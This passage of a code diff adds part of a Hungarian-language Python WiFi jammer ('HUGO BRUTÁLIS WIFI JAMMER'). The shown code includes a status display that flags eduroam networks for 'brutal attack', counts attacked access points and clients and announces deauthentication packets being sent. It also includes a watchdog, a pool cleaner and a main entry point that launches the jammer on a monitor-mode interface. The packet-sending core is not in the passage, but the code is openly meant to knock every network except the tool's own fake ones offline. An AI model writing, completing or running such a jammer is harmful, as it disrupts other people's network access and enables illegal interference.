+                status = f"{Szinek.PIROS}💀{Szinek.ALAP}" if csatorna == self.allapot.monitor_csatorna else f"{Szinek.SARGA}⚡{Szinek.ALAP}"
+                tamadva = f"{Szinek.PIROS}[TÁMADVA]{Szinek.ALAP}" if (kliens, ap) in self.allapot.tamadott_kliensek else f"{Szinek.KEK}[FIGYELÉS]{Szinek.ALAP}"
+                print(f"   {status} {kliens[:8]}... -> {ap[:8]}... [{csatorna}] {tamadva}")
+        
+        # Felfedezett hálózatok
+        with self.allapot.ap_lock:
+            aktualis_apk = list(self.allapot.apk)[-8:]
+        
+        if aktualis_apk:
+            print(f"\n{Szinek.ZOLD}📶 FELFEDEZETT HÁLÓZATOK:{Szinek.ALAP}")
+            for bssid, csatorna, ssid in aktualis_apk:
+                if "eduroam" in ssid.lower():
+                    szin = f"{Szinek.PIROS}▓▓▓{Szinek.ALAP}"
+                    status = f"{Szinek.PIROS}[EDUROAM - BRUTÁLIS TÁMADÁS]{Szinek.ALAP}"
+                elif bssid in self.allapot.tamadott_apk:
+                    szin = f"{Szinek.PIROS}▓▓▓{Szinek.ALAP}"
+                    status = f"{Szinek.PIROS}[AKTÍV TÁMADÁS]{Szinek.ALAP}"
+                elif csatorna == self.allapot.monitor_csatorna:
+                    szin = f"{Szinek.SARGA}▓▓▓{Szinek.ALAP}"
+                    status = f"{Szinek.SARGA}[FIGYELÉS]{Szinek.ALAP}"
+                else:
+                    szin = f"{Szinek.KEK}▓▓▓{Szinek.ALAP}"
+                    status = f"{Szinek.KEK}[SZÜNET]{Szinek.ALAP}"
+                
+                print(f"   {szin} {ssid[:20]:20} [{csatorna}] {status}")
+        
+        # HUGO információk
+        print(f"\n{Szinek.LILA}🎭 HUGO BRUTÁLIS RENDSZER:{Szinek.ALAP}")
+        print(f"   🛡️  Védett HUGO hálózatok: {len(self.allapot.hamis_apk)}")
+        print(f"   📡 Aktív HUGO AP sugárzás")
+        print(f"   💀 Minden más hálózat BRUTÁLISAN megtámadva")
+        
+        # 🔥 ÚJ: Támadás összegzés
+        print(f"\n{Szinek.PIROS}💀 TÁMADÁS ÖSSZEGZÉS:{Szinek.ALAP}")
+        print(f"   🔴 Eddig támadva: {statok['tamadott_apk']} AP + {statok['tamadott_kliensek']} kliens")
+        print(f"   🎓 Eduroam célpontok: {statok['eduroam_talalat']}")
+        print(f"   ⚡ {Szinek.PIROS}BRUTÁLIS DEAUTH CSOMAGOK AKTÍVAN SZÓRÓDNAK!{Szinek.ALAP}")
+        
+        print(f"\n{Szinek.SARGA}═" * 90 + Szinek.ALAP)
+        print(f"{Szinek.PIROS}Ctrl+C a BRUTÁLIS TÁMADÁS leállításához{Szinek.ALAP}")
+
+    @safe_thread_wrapper
+    def _watchdog_monitor(self):
+        """Watchdog monitor - JAVÍTVA: 20 másodperces timeout"""
+        self.allapot.update_heartbeat("watchdog")
+        
+        while not self.allapot.leallas_esemeny.is_set():
+            try:
+                heartbeat_status = self.allapot.get_heartbeat_status()
+                jelenlegi_ido = time.time()
+                
+                for thread_name, last_beat in heartbeat_status.items():
+                    if jelenlegi_ido - last_beat > 20.0:  # 🔥 JAVÍTVA: 20 másodperc timeout
+                        self.allapot._debug_log(f"🆘 Watchdog: {thread_name} lefagyott! ({(jelenlegi_ido - last_beat):.1f}s)")
+                
+                self.allapot.update_heartbeat("watchdog")
+                time.sleep(10.0)  # 10 másodpercenként ellenőriz
+                
+            except Exception as e:
+                self.allapot._debug_log(f"Watchdog hiba: {e}")
+                time.sleep(20)
+
+    @safe_thread_wrapper
+    def _pool_cleaner(self):
+        """Object pool takarító"""
+        self.allapot.update_heartbeat("pool_cleaner")
+        
+        while not self.allapot.leallas_esemeny.is_set():
+            try:
+                self.allapot.clean_object_pool()
+                self.allapot.update_heartbeat("pool_cleaner")
+                time.sleep(60.0)  # 60 másodpercenként takarít
+            except Exception as e:
+                self.allapot._debug_log(f"Pool cleaner hiba: {e}")
+                time.sleep(120)
+
+# 🎯 Brutális Parancssori Interfész
+def letrehoz_brutalis_parser() -> argparse.ArgumentParser:
+    parser = argparse.ArgumentParser(
+        description="🚀 HUGO BRUTÁLIS WIFI JAMMER - NINCS MENEKÜLÉS",
+        formatter_class=argparse.RawDescriptionHelpFormatter
+    )
+    
+    parser.add_argument("-i", "--interface", default="wlan0mon", 
+                       help="Monitor módú interfész (alap: wlan0mon)")
+    
+    return parser
+
+# 💀 Fő Brutális Belépési Pont
+def main():
+    try:
+        parser = letrehoz_brutalis_parser()
+        args = parser.parse_args()
+        
+        config = BrutalisKonfig(
+            interface=args.interface
+        )
+        
+        jammer = HugoBrutalisJammer(config)
+        signal(SIGINT, lambda s, f: jammer.leallas())
+        jammer.inditas()
+        
+    except KeyboardInterrupt:
+        print(f"\n{Szinek.PIROS}💀 BRUTÁLIS TÁMADÁS MEGSZAKÍTVA{Szinek.ALAP}")
+    except Exception as e:
+        print(f"{Szinek.PIROS}💥 VÉGZETES BRUTÁLIS HIBA: {e}{Szinek.ALAP}")
+        import traceback
+        traceback.print_exc()
+        sys.exit(1)
+
+if __name__ == "__main__":
+    main()
